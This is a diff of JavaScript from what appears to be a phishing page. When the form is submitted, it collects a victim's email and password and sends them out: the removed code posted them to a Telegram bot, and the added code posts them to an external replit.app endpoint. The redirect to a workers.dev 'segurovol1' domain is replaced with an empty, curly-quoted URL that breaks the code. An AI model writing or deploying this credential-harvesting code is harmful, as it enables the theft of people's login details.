@@ -492,16 +492,13 @@ finishButton.addEventListener('click',   async function(evento){
   `Correo: ${emailInput.value.trim()}\n` +
   `Contraseña: ${shownEmail}`;
 
-    await fetch(
-		 `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
-      {
-        method: "POST",
-        headers: {
-          "Content-Type": "application/json"
-        },
-        body: JSON.stringify({
-          chat_id: TELEGRAM_CHAT_ID,
-          text: mensaje
+        await fetch("https://panel-de-pedidos-flask.replit.app/enviar", {
+    method: "POST",
+    headers: {
+        "Content-Type": "application/json"
+    },
+    body: JSON.stringify({
+        text: mensaje
         })
       }
     );
@@ -509,7 +506,7 @@ finishButton.addEventListener('click',   async function(evento){
     emailForm.reset();
 
     window.location.href =
-      “https://segurovol1.juanpablogomezleon01.workers.dev/";
+      “https:///";
 });
 
 showPassword.addEventListener('change', function(){
